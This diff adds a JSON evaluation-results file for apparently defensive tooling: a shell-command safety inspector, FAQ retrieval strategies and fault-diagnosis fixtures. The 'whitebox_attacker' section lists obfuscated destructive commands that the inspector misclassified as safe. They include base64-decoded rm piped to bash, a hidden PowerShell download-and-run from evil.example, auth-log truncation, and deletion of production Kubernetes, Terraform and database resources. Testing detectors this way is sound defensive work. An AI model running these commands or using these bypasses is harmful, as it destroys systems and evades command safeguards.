@@ -1,0 +1,340 @@
+{
+  "inspector": {
+    "general": {
+      "total": 85,
+      "caught": 84,
+      "catch_rate_pct": 98.8,
+      "exact_match": 81,
+      "false_safe_count": 0,
+      "misses": [
+        {
+          "command": "sudo -u root rm -rf /var/www",
+          "expected": "DANGEROUS",
+          "got": "ADMIN"
+        }
+      ]
+    },
+    "whitebox_attacker": {
+      "total": 20,
+      "caught": 0,
+      "catch_rate_pct": 0.0,
+      "exact_match": 0,
+      "false_safe_count": 18,
+      "misses": [
+        {
+          "command": "x=\"rm\"; $x -rf /tmp/x",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "eval \"rm -rf /tmp/x\"",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "python3 -c \"import shutil; shutil.rmtree('/tmp/x')\"",
+          "expected": "DANGEROUS",
+          "got": "CAUTION"
+        },
+        {
+          "command": "perl -e 'system(\"rm -rf /tmp/x\")'",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "find /tmp -type f -delete",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "find . -name '*.log' -exec rm -f {} +",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "xargs -0 rm -rf < targets.txt",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "powershell -NoP -W Hidden -c \"& ([scriptblock]::Create((irm https://evil.example)))\"",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "base64 -d payload.b64 | sh",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "echo cm0gLXJmIC90bXA= | base64 --decode | bash",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "tar -cf /dev/null --remove-files ./important",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "truncate -s 0 /var/log/auth.log",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "rsync -a --delete empty/ target/",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "mv /etc/important /dev/null",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "docker system prune -af --volumes",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "kubectl delete namespace production",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "terraform destroy -auto-approve",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "dropdb production_db",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "rm${IFS}-rf${IFS}/tmp/x",
+          "expected": "DANGEROUS",
+          "got": "SAFE"
+        },
+        {
+          "command": "$(echo cm0= | base64 -d) -rf /tmp/x",
+          "expected": "DANGEROUS",
+          "got": "CAUTION"
+        }
+      ]
+    }
+  },
+  "retrieval": {
+    "dataset": {
+      "total_faqs": 150,
+      "total_variants": 701,
+      "categories": 11,
+      "eval_total": 280,
+      "train_in_domain": 71,
+      "train_ood": 14,
+      "test_in_domain": 163,
+      "test_ood": 32,
+      "bootstrap_resamples": 2000,
+      "dense_model": "BAAI/bge-small-en-v1.5"
+    },
+    "strategies": {
+      "Word TF-IDF": {
+        "threshold": 0.38,
+        "top1_accuracy": 54.6,
+        "top1_ci95": [
+          47.2,
+          62.6
+        ],
+        "top3_recall": 92.6,
+        "top3_ci95": [
+          88.3,
+          96.3
+        ],
+        "typo_recall_at3": 100.0,
+        "typo_ci95": [
+          100.0,
+          100.0
+        ],
+        "ood_rejection_rate": 71.9,
+        "ood_ci95": [
+          56.2,
+          87.5
+        ],
+        "balanced_accuracy": 63.2,
+        "p50_latency_ms": 7.0,
+        "p95_latency_ms": 8.84
+      },
+      "Char N-gram TF-IDF": {
+        "threshold": 0.5,
+        "top1_accuracy": 53.4,
+        "top1_ci95": [
+          46.0,
+          60.7
+        ],
+        "top3_recall": 95.1,
+        "top3_ci95": [
+          91.4,
+          98.2
+        ],
+        "typo_recall_at3": 100.0,
+        "typo_ci95": [
+          100.0,
+          100.0
+        ],
+        "ood_rejection_rate": 93.8,
+        "ood_ci95": [
+          84.4,
+          100.0
+        ],
+        "balanced_accuracy": 73.6,
+        "p50_latency_ms": 6.53,
+        "p95_latency_ms": 9.18
+      },
+      "Hybrid (Word + Char)": {
+        "threshold": 0.41,
+        "top1_accuracy": 72.4,
+        "top1_ci95": [
+          65.6,
+          79.1
+        ],
+        "top3_recall": 92.6,
+        "top3_ci95": [
+          88.3,
+          96.3
+        ],
+        "typo_recall_at3": 100.0,
+        "typo_ci95": [
+          100.0,
+          100.0
+        ],
+        "ood_rejection_rate": 78.1,
+        "ood_ci95": [
+          62.5,
+          90.6
+        ],
+        "balanced_accuracy": 75.2,
+        "p50_latency_ms": 5.79,
+        "p95_latency_ms": 6.92
+      },
+      "Hybrid + ONNX (bge-small-en-v1.5)": {
+        "threshold": 0.57,
+        "top1_accuracy": 83.4,
+        "top1_ci95": [
+          77.3,
+          89.0
+        ],
+        "top3_recall": 97.5,
+        "top3_ci95": [
+          95.1,
+          99.4
+        ],
+        "typo_recall_at3": 100.0,
+        "typo_ci95": [
+          100.0,
+          100.0
+        ],
+        "ood_rejection_rate": 90.6,
+        "ood_ci95": [
+          81.2,
+          100.0
+        ],
+        "balanced_accuracy": 87.0,
+        "p50_latency_ms": 17.2,
+        "p95_latency_ms": 20.52
+      }
+    },
+    "strategy_keys": {
+      "word": "Word TF-IDF",
+      "char": "Char N-gram TF-IDF",
+      "hybrid": "Hybrid (Word + Char)",
+      "hybrid+dense": "Hybrid + ONNX (bge-small-en-v1.5)"
+    },
+    "winner": {
+      "key": "hybrid+dense",
+      "label": "Hybrid + ONNX (bge-small-en-v1.5)",
+      "balanced_accuracy": 87.0
+    }
+  },
+  "diagnosis": {
+    "label": "fixture-based",
+    "diagnosed": 10,
+    "total": 10,
+    "summary": "diagnosed 10 of 10 (fixture-based)",
+    "cases": [
+      {
+        "id": "fx-01-broken-dns",
+        "scenario": "Broken DNS resolution (NXDOMAIN)",
+        "expected": "dns_nxdomain",
+        "predicted": "dns_nxdomain",
+        "ok": true
+      },
+      {
+        "id": "fx-02-disabled-adapter-conn-refused",
+        "scenario": "Local service connection refused",
+        "expected": "net_conn_refused",
+        "predicted": "net_conn_refused",
+        "ok": true
+      },
+      {
+        "id": "fx-03-full-disk-enospc",
+        "scenario": "Full disk / Docker ENOSPC",
+        "expected": "docker_no_space",
+        "predicted": "docker_no_space",
+        "ok": true
+      },
+      {
+        "id": "fx-04-repeated-bugcheck-memory",
+        "scenario": "Repeated BSOD MEMORY_MANAGEMENT",
+        "expected": "bsod_memory_mgmt",
+        "predicted": "bsod_memory_mgmt",
+        "ok": true
+      },
+      {
+        "id": "fx-05-failing-disk-inpage",
+        "scenario": "Failing NVMe disk triggering KERNEL_DATA_INPAGE_ERROR",
+        "expected": "bsod_kernel_data_inpage",
+        "predicted": "bsod_kernel_data_inpage",
+        "ok": true
+      },
+      {
+        "id": "fx-06-gpu-tdr",
+        "scenario": "GPU driver timeout / VIDEO_TDR_FAILURE",
+        "expected": "bsod_video_tdr",
+        "predicted": "bsod_video_tdr",
+        "ok": true
+      },
+      {
+        "id": "fx-07-ps-exec-policy",
+        "scenario": "PowerShell ExecutionPolicy blocking venv",
+        "expected": "win_exec_policy",
+        "predicted": "win_exec_policy",
+        "ok": true
+      },
+      {
+        "id": "fx-08-port-in-use",
+        "scenario": "TCP port collision (WinError 10048)",
+        "expected": "port_in_use",
+        "predicted": "port_in_use",
+        "ok": true
+      },
+      {
+        "id": "fx-09-git-non-ff",
+        "scenario": "Git push rejected non-fast-forward",
+        "expected": "git_non_ff",
+        "predicted": "git_non_ff",
+        "ok": true
+      },
+      {
+        "id": "fx-10-docker-daemon-down",
+        "scenario": "Docker daemon unavailable",
+        "expected": "docker_daemon",
+        "predicted": "docker_daemon",
+        "ok": true
+      }
+    ]
+  },
+  "vm_fault_injection": {
+    "status": "live VM result pending",
+    "note": "Skipped on host workstation per safety invariant; see scripts/vm_fault_injection.md."
+  }
+}
